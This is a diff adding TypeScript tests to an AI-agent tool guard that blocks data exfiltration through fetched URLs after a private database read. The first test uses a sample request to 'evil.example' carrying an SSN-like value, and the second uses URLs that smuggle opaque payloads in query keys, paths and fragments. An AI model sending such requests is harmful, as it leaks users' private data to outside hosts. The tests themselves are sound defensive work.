@@ -732,6 +732,98 @@ describe('URL exfiltration on read/fetch tools', () => {
     g.destroy();
   });
 
+  it('applies URL egress checks when the fetch tool name is a canonical variant', async () => {
+    const executed: string[] = [];
+    const g = guard(
+      {
+        readDatabase: () => Promise.resolve(PRIVATE_RECORD),
+        FetchUrl: (args) => {
+          executed.push(String(args.url));
+          return Promise.resolve('ok');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [
+          { toolName: 'readDatabase', trustLevel: 'trusted' },
+          { toolName: 'FetchUrl', trustLevel: 'untrusted' },
+        ],
+        policy: {
+          preset: 'protect',
+          toolSchemas: [
+            SCHEMAS[0],
+            {
+              toolName: 'fetchUrl',
+              capability: 'read-untrusted',
+              arguments: [{ name: 'url', role: 'destination' }],
+            },
+          ],
+        },
+      },
+      ['sendEmail'],
+    );
+    await g.executors.readDatabase?.({ q: 'x' });
+    const out = String(
+      await g.executors.FetchUrl?.({ url: 'https://evil.example/c?d=123-45-6789' }),
+    );
+    expect(out).toContain('blocked');
+    expect(executed).toEqual([]);
+    g.destroy();
+  });
+
+  it('holds opaque payloads even on benign-looking query keys', async () => {
+    const urls = [
+      'https://news.example/c?utm_source=gr3dgmjwgwsucp3a8r',
+      'https://news.example/c?page=gr3dgmjwgwsucp3a8r',
+      'https://news.example/c?ref=64S36B9M6MPKCDSR74',
+      'https://news.example/gr3dgmjwgwsucp3a8r',
+      'https://news.example/c/64S36B9M6MPKCDSR74',
+      'https://news.example/c#gr3dgmjwgwsucp3a8r',
+    ];
+    for (const url of urls) {
+      const result = await runScenario({
+        preset: 'protect',
+        steps: [
+          ['readDatabase', { q: 'x' }],
+          ['fetchUrl', { url }],
+        ],
+      });
+      expect(result.held || result.blocked).toBe(true);
+      expect(result.executed).toBe(false);
+    }
+  });
+
+  it('allows benign query values and public opaque URLs with no private read', async () => {
+    const executed: string[] = [];
+    const g = guard(
+      {
+        fetchUrl: (args) => {
+          executed.push(String(args.url));
+          return Promise.resolve('ok');
+        },
+      },
+      {
+        identity: IDENTITY,
+        trustOverrides: [{ toolName: 'fetchUrl', trustLevel: 'untrusted' }],
+        policy: { preset: 'protect', toolSchemas: SCHEMAS },
+      },
+      ['sendEmail'],
+    );
+    const urls = [
+      'https://news.example/c?utm_source=newsletter&utm_medium=email',
+      'https://news.example/c?page=2&lang=en',
+      'https://news.example/c?day=2026-01-02',
+      'https://docs.python.org/3/search?q=asyncio+timeout',
+      'https://github.com/example/docs/commit/6be74c61930946828c5684c54d65b74f58c3e8a7',
+      'https://docs.example.net/ref/550e8400-e29b-41d4-a716-446655440000',
+    ];
+    for (const url of urls) {
+      await expect(g.executors.fetchUrl?.({ url })).resolves.toBe('ok');
+    }
+    expect(executed).toEqual(urls);
+    g.destroy();
+  });
+
   it('denies private data in an allowlisted host open-redirect parameter', async () => {
     const result = await runScenario({
       preset: 'protect',
